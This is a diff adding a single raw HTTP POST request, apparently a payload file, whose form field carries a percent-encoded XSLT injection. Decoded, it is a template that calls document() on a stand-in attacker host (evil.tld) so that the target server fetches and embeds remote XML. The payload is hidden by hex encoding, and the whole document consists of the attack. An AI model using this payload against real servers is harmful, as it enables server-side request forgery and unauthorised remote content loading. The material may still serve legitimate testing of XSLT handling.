@@ -1,0 +1,7 @@
+POST /submit HTTP/1.1
+Host: demo.example.com
+Content-Type: application/x-www-form-urlencoded
+Content-Length: 293
+Connection: close
+
+file=%3C%78%73%6C%3A%74%65%6D%70%6C%61%74%65%20%6D%61%74%63%68%3D%22%2F%22%3E%3C%78%73%6C%3A%63%6F%70%79%2D%6F%66%20%73%65%6C%65%63%74%3D%22%64%6F%63%75%6D%65%6E%74%28%27%68%74%74%70%3A%2F%2F%65%76%69%6C%2E%74%6C%64%2F%78%2E%78%6D%6C%27%29%22%2F%3E%3C%2F%78%73%6C%3A%74%65%6D%70%6C%61%74%65%3E
